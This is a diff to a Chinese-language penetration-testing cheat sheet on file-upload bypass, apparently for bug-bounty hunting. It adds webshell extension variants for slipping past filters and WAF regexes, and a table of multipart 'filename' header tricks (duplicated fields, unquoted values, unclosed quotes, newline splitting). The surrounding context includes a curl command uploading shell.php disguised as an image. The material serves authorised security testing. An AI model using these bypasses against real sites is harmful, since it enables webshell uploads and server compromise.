@@ -83,6 +83,9 @@ curl -F "file=@shell.php;type=image/jpeg;filename=shell.php" "https://target/upl
 # 扩展名绕过变体
 shell.php.jpg  shell.php%00.jpg  shell.phtml  shell.php5  shell.phar  shell.PhP
 shell.php.   shell.php    shell.asp;.jpg   shell.php::$DATA   shell.pphphp
+shell.php. .   shell.php%20   shell.php%2e   shell.pHp3   shell.pHp7   shell.pht
+shell.a?s?m?x        # ? 变形绕 WAF 正则（.NET 站）
+shell.asmx  shell.soap  shell.ashx     # .NET 站：asmx/soap 在部分 WAF 规则里覆盖较弱（经验判断，无统计）
 ```
 
 ### 4.2 Webshell 内容免杀 `[本地 src-hunter]`
@@ -179,6 +182,24 @@ if (AllowedExtension(file))                     // 只查【源文件】扩展�
 4. **列表过滤 ≠ 文件不存在**：管理界面列表通常也按同一白名单过滤，复制出的 `.aspx` 在界面上看不到，但 URL 可直接访问。
 
 **同类可测点**：重命名、移动、目录复制、ZIP 解压后的落盘、模板/皮肤/插件导入、图片压缩产生的派生文件 —— 任一条路径只要漏了同一套校验，白名单就形同虚设。
+
+### 4.8 WAF 的 multipart `filename` 字段骚操作 `[本地 src-vuln-hunter upload-bypass]`
+
+有些保护不在应用层，而在 WAF 解析 multipart 的方式上：**WAF 与后端对同一段 header 解析出不同的 filename**，就产生差分。
+
+| 手法 | 形态 | 原理 |
+|---|---|---|
+| 双写 `filename` | 同一段里放两个 `filename=` | 部分 WAF 只判第一个，后端取最后一个 |
+| 去引号 | `filename=shell.php`（不加引号） | 依赖引号的 WAF 规则解析失败后被跳过 |
+| 大小写变化 | `FileName=` / `FILEname=` | 规则大小写敏感 |
+| 换行 | `filename="shell.\nphp"` | 后端拼接/规范化后恢复 |
+| **不闭合引号** | `filename="shell.php; name="file` | WAF 把后续内容当同一行（判下一行「无害」），后端按自己规则截断 |
+| 同行双写 + 不闭合 | 上述组合 | 差分最大，命中率最高 |
+| 后缀置空 | `filename=""` / `filename=shell.` | 探测「无后缀」路径是否走另一套逻辑 |
+
+- 判据：**上传后落地文件名 = 可执行后缀，且直链访问真的执行**。WAF 返回 200 不代表落地成功，必须按 4.7 的「路径获取 + 直链验证」两步走。
+- 只改一个变量、逐个试；组合手法在单条不成立后再上。
+- 探针文件用最小证明内容（打印时间/主机名），**测完即删**，并在报告痕迹清单里登记。
 
 ## 5. 工具用法
 
